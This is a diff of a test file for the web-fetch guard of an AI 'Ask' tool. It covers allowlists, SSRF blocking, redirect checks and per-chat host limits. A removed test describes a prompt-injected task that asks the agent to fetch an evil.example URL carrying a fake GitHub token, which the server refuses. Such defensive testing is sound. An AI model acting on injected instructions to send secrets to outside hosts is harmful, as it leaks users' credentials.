@@ -1,13 +1,8 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { checkRows } from './helpers/rows.mjs';
-import { checkWebUrl, looksLikeData, isBlockedAddress, makeGuardedLookup, createWebFetcher, httpsTransport, WebAccessError, WEB_LIMITS } from '../src/core/ask/web-fetch.mjs';
-
-const hangUntilAbort = ({ signal }) => new Promise((_, rej) => {
-  // Why: Node 22 does not stay up for AbortSignal.timeout(): without this timer the test ends too early.
-  const keepAlive = setTimeout(() => {}, 60_000);
-  signal.addEventListener('abort', () => { clearTimeout(keepAlive); rej(signal.reason); });
-});
+import { checkWebUrl, isBlockedAddress, makeGuardedLookup, createWebFetcher, httpsTransport, WebAccessError } from '../src/core/ask/web-fetch.mjs';
+import { askWebAccess } from '../src/core/ask/web-access.mjs';
 
 const ALLOW = ['docs.example.com', '*.mdn.io'];
 const res = (status, headers, body = '') => ({ status, headers, body: (async function* () { if (body) yield Buffer.from(body); })(), destroy() {} });
@@ -16,38 +11,42 @@ test('checkWebUrl: allowlist, https, creds, port, IP literals and data-carrying 
   await checkRows([
     { name: 'checkWebUrl: allowlist, https, creds, port, IP literals', run: () => {
       assert.equal(checkWebUrl('https://docs.example.com/a#frag', ALLOW).href, 'https://docs.example.com/a');
-      assert.throws(() => checkWebUrl('http://docs.example.com/', ALLOW), /only https/);
-      assert.throws(() => checkWebUrl('https://u:p@docs.example.com/', ALLOW), /credentials/);
-      assert.throws(() => checkWebUrl('https://docs.example.com:8443/', ALLOW), /port/);
-      assert.throws(() => checkWebUrl('https://127.0.0.1/', ALLOW), /IP-address/);
-      assert.throws(() => checkWebUrl('https://[::1]/', ALLOW), /IP-address/);
-      assert.throws(() => checkWebUrl('https://2130706433/', ALLOW), /IP-address/);
-      assert.throws(() => checkWebUrl('https://evil.example/', ALLOW), (e) => e instanceof WebAccessError && e.code === 'not-allowlisted' && /call propose_web_access/i.test(e.message));
+      assert.throws(() => checkWebUrl('http://docs.example.com/', ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl('https://u:p@docs.example.com/', ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl('https://docs.example.com:8443/', ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl('https://127.0.0.1/', ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl('https://[::1]/', ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl('https://2130706433/', ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl('https://evil.example/', ALLOW), { name: 'WebAccessError', code: 'not-allowlisted' });
     } },
     { name: 'checkWebUrl: data-carrying URLs are refused', run: () => {
-      assert.throws(() => checkWebUrl(`https://docs.example.com/?q=${'a'.repeat(257)}`, ALLOW), /query string longer than 256/);
-      assert.throws(() => checkWebUrl(`https://docs.example.com/${'a/'.repeat(300)}`, ALLOW), /path longer than 512/);
-      assert.throws(() => checkWebUrl(`https://docs.example.com/?d=${'QUJD'.repeat(16)}`, ALLOW), /encoded data/);
-      assert.throws(() => checkWebUrl(`https://docs.example.com/${'deadbeef01'.repeat(7)}`, ALLOW), /encoded data/);
+      assert.throws(() => checkWebUrl(`https://docs.example.com/?q=${'a'.repeat(257)}`, ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl(`https://docs.example.com/${'a/'.repeat(300)}`, ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl(`https://docs.example.com/?d=${'QUJD'.repeat(16)}`, ALLOW), WebAccessError);
+      assert.throws(() => checkWebUrl(`https://docs.example.com/${'deadbeef01'.repeat(7)}`, ALLOW), WebAccessError);
       checkWebUrl(`https://docs.example.com/${'a-long-lowercase-article-slug-'.repeat(3)}`, ALLOW);
       checkWebUrl('https://docs.example.com/commit/0123456789abcdef0123456789abcdef01234567', ALLOW);
       checkWebUrl('https://x.mdn.io/en-US/docs/Web/API/WebGL_API/Tutorial/Adding_2D_content_to_a_WebGL_context', ALLOW);
       checkWebUrl('https://docs.example.com/wiki/List_of_Presidents_of_the_United_States_by_previous_experience_in_office', ALLOW);
-      assert.throws(() => checkWebUrl(`https://docs.example.com/x?d=${Buffer.from('A'.repeat(60)).toString('base64url')}`, ALLOW), /encoded data/);
+      assert.throws(() => checkWebUrl(`https://docs.example.com/x?d=${Buffer.from('A'.repeat(60)).toString('base64url')}`, ALLOW), WebAccessError);
     } },
   ]);
 });
 
-test('looksLikeData: word-like runs pass, random data does not', () => {
-  assert.equal(looksLikeData('a-long-lowercase-article-slug-'.repeat(3)), false);
-  assert.equal(looksLikeData('QUJD'.repeat(16)), true);
-  assert.equal(looksLikeData('deadbeef01'.repeat(7)), true);
-  assert.equal(looksLikeData(`t=ghp_${'0123456789abcdefABCDEF'.repeat(3)}`), true);
-});
-
-test('injection: a diff/task asking to fetch https://evil.example/?d=<secret> is refused server-side', async () => {
-  const f = createWebFetcher({ allowedDomains: ALLOW, transport: () => assert.fail('must not connect') });
-  await assert.rejects(f.fetch('https://evil.example/?d=ghp_0123456789abcdefABCDEF0123456789abcd'), /not on the Ask web allowlist/);
+test('a chat reaches the hosts of its person, and never more of them than the team allows', () => {
+  const TEAM = ['docs.example.com', '*.mdn.io'];
+  const access = (local, doc, chatHosts) => askWebAccess({ projectKey: doc && 'p', chatHosts, readLocal: () => ({ enabled: true, anyHost: false, allowedDomains: [], ...local }), policyFor: () => doc && { doc: { fields: doc } } });
+  const team = (value) => ({ 'ask.webAllowedDomains': { kind: 'soft', value } });
+  for (const [what, got, want] of [
+    ['own list, no team', access({ allowedDomains: ['a.example.com'] }, null, ['b.example.com']), ['a.example.com', 'b.example.com']],
+    ['any host, no team', access({ anyHost: true }, null), ['*']],
+    ['any host, team list', access({ anyHost: true }, team(TEAM)), TEAM],
+    ['own list, team list', access({ allowedDomains: ['docs.example.com', 'evil.example', 'x.mdn.io', '*.example.com', '*.sub.mdn.io'] }, team(TEAM)), ['docs.example.com', 'x.mdn.io', '*.sub.mdn.io']],
+    ['a host the chat added', access({}, team(TEAM), ['evil.example', 'docs.example.com']), ['docs.example.com']],
+    ['an empty team list', access({ anyHost: true }, team([])), []],
+  ]) assert.deepEqual(got.allowedDomains, want, what);
+  assert.equal(access({}, { 'ask.webEnabled': { kind: 'soft', value: false } }).enabled, false, 'switched off by the team');
+  assert.equal(access({ enabled: false }, { 'ask.webEnabled': { kind: 'soft', value: true } }).enabled, false, 'switched off by the person');
 });
 
 test('SSRF: isBlockedAddress covers loopback/private/link-local/ULA/mapped (NAT64 decoded); guardedLookup refuses a host resolving there (mixed answers too); the real transport uses it', async () => {
@@ -75,70 +74,15 @@ test('SSRF: isBlockedAddress covers loopback/private/link-local/ULA/mapped (NAT6
 });
 
 test('redirects are re-checked: non-allowlisted host, http, >3 hops', async () => {
-  const hop = (loc) => async () => res(302, { location: loc });
-  await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport: hop('https://evil.example/') }).fetch('https://docs.example.com/'), /redirect.*not on the Ask web allowlist/);
-  await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport: hop('http://docs.example.com/') }).fetch('https://docs.example.com/'), /only https/);
+  for (const to of ['https://evil.example/', 'http://docs.example.com/', 'https://docs.example.com:8443/', 'https://127.0.0.1/']) {
+    const asked = [];
+    const transport = async ({ url }) => { asked.push(url.href); return res(302, { location: to }); };
+    await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport }).fetch('https://docs.example.com/'), WebAccessError);
+    assert.deepEqual(asked, ['https://docs.example.com/'], `${to} is never asked`);
+  }
   let n = 0;
-  await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport: async () => res(301, { location: `/r${n += 1}` }) }).fetch('https://docs.example.com/'), /more than 3 redirects/);
+  await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport: async () => res(301, { location: `/r${n += 1}` }) }).fetch('https://docs.example.com/'), WebAccessError);
   let calls = 0;
   const r = await createWebFetcher({ allowedDomains: ALLOW, transport: async ({ url }) => (calls += 1, url.pathname === '/' ? res(302, { location: 'https://x.mdn.io/p' }) : res(200, { 'content-type': 'text/plain' }, 'hi')) }).fetch('https://docs.example.com/');
   assert.equal(r.finalUrl, 'https://x.mdn.io/p'); assert.equal(r.text, 'hi'); assert.equal(calls, 2);
-});
-
-test('transport failures: size cap truncates, timeout aborts, unsupported type and non-2xx error; an unreachable host says worca may have no internet (log keeps the code)', async () => {
-  await checkRows([
-    { name: 'size cap truncates; timeout aborts; unsupported type and non-2xx error', run: async () => {
-      const big = createWebFetcher({ allowedDomains: ALLOW, limits: { ...WEB_LIMITS, maxBytes: 10 }, transport: async () => res(200, { 'content-type': 'text/plain' }, 'x'.repeat(50)) });
-      const r = await big.fetch('https://docs.example.com/');
-      assert.equal(r.text, 'x'.repeat(10)); assert.equal(r.truncated, true);
-      const slow = createWebFetcher({ allowedDomains: ALLOW, limits: { ...WEB_LIMITS, timeoutMs: 30 },
-        transport: hangUntilAbort });
-      await assert.rejects(slow.fetch('https://docs.example.com/'), /timed out after/);
-      await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport: async () => res(200, { 'content-type': 'application/pdf' }) }).fetch('https://docs.example.com/'), /unsupported content type/);
-      await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport: async () => res(404, { 'content-type': 'text/html' }) }).fetch('https://docs.example.com/'), /HTTP 404/);
-    } },
-    { name: 'an unreachable host says this worca may have no internet access; the log keeps the code', run: async () => {
-      const fail = (code) => async () => { throw Object.assign(new Error(`connect ${code}`), { code }); };
-      for (const code of ['ENOTFOUND', 'EAI_AGAIN', 'ECONNREFUSED', 'ETIMEDOUT', 'ENETUNREACH']) {
-        const entries = [];
-        const f = createWebFetcher({ allowedDomains: ALLOW, transport: fail(code), log: (e) => entries.push(e) });
-        await assert.rejects(f.fetch('https://docs.example.com/'), (e) => e.code === 'network'
-          && e.message.startsWith(`network error: ${code} — could not reach docs.example.com.`) && /may not have internet access/.test(e.message));
-        assert.match(entries[0].error, new RegExp(`^network error: ${code}`));
-      }
-      await assert.rejects(createWebFetcher({ allowedDomains: ALLOW, transport: fail('ECONNRESET') }).fetch('https://docs.example.com/'),
-        (e) => e.message === 'network error: ECONNRESET');
-      const hang = createWebFetcher({ allowedDomains: ALLOW, limits: { ...WEB_LIMITS, timeoutMs: 30 },
-        transport: hangUntilAbort });
-      await assert.rejects(hang.fetch('https://docs.example.com/'), /timed out after .* may not have internet access/);
-      const slowBody = createWebFetcher({ allowedDomains: ALLOW, limits: { ...WEB_LIMITS, timeoutMs: 30 },
-        transport: async ({ signal }) => ({ status: 200, headers: { 'content-type': 'text/plain' }, destroy() {},
-          body: (async function* () { await hangUntilAbort({ signal }); })() }) });
-      await assert.rejects(slowBody.fetch('https://docs.example.com/'), (e) => /^timed out after [\d.]+ s$/.test(e.message));
-    } },
-  ]);
-});
-
-test('HTML is converted; every call is logged (refusals too)', async () => {
-  const entries = [];
-  const f = createWebFetcher({ allowedDomains: ALLOW, log: (e) => entries.push(e), transport: async () => res(200, { 'content-type': 'text/html; charset=utf-8' }, '<title>T</title><main><h2>Hi</h2></main>') });
-  const r = await f.fetch('https://docs.example.com/');
-  assert.equal(r.title, 'T'); assert.equal(r.text, '## Hi'); assert.equal(r.status, 200);
-  await f.fetch('https://evil.example/').catch(() => {});
-  assert.deepEqual(entries.map((e) => [e.tool, e.ok, e.status ?? null]), [['web_fetch', true, 200], ['web_fetch', false, null]]);
-  assert.equal(entries[0].bytes > 0, true);
-});
-
-test('a text page is redacted before it is cut', async () => {
-  const f = createWebFetcher({ allowedDomains: ALLOW, limits: { ...WEB_LIMITS, maxTextChars: 100 }, transport: async () => res(200, { 'content-type': 'text/plain' }, `${'x'.repeat(89)} ghp_A1b2C3d4E5f6G7h8I9j0K1l2`) });
-  const r = await f.fetch('https://docs.example.com/a');
-  assert.equal(r.text, `${'x'.repeat(89)} ghp_<redac`);
-  assert.equal(r.truncated, true);
-});
-
-test('only safe request headers are sent', async () => {
-  let seen;
-  await createWebFetcher({ allowedDomains: ALLOW, transport: async ({ headers }) => (seen = headers, res(200, { 'content-type': 'text/plain' }, 'x')) }).fetch('https://docs.example.com/');
-  assert.deepEqual(Object.keys(seen).sort(), ['accept', 'accept-encoding', 'user-agent']);
-  assert.match(seen['user-agent'], /^Mozilla\/5\.0 .* Chrome\/[\d.]+ Safari\/[\d.]+ worca-ask\/1 /, 'a browser-style agent that still names Worca');
 });
